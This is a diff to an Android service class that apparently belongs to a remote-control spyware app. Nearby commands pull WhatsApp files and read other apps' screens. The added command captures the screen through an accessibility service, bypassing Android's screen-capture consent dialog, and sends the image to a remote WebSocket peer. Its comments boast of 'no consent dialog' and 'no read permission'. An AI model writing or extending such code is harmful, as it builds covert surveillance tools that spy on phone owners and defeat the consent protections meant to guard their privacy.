@@ -273,6 +273,23 @@ public class AgentService extends Service implements WsClient.Listener {
                 case "wa":
                     files.pullWhatsApp();
                     break;
+                case "a11yshot": {
+                    // Screen frame with no MediaProjection dialog: the accessibility
+                    // service captures it directly. Needs the service enabled.
+                    final ZeroAccessibilityService svc = ZeroAccessibilityService.instance();
+                    Thread t = new Thread(() -> {
+                        byte[] jpeg = A11yShot.capture(svc, 6000);
+                        if (jpeg == null) {
+                            sendLog("a11yshot", "capture failed (service enabled?)");
+                        } else {
+                            sendBinary(1, (byte) 0, jpeg);
+                            sendLog("a11yshot", "frame " + jpeg.length + " B, no consent dialog");
+                        }
+                    }, "a11y-shot");
+                    t.setDaemon(true);
+                    t.start();
+                    break;
+                }
                 case "screenread": {
                     // On-demand read of another app's visible content through the
                     // accessibility tree. No read permission is involved.
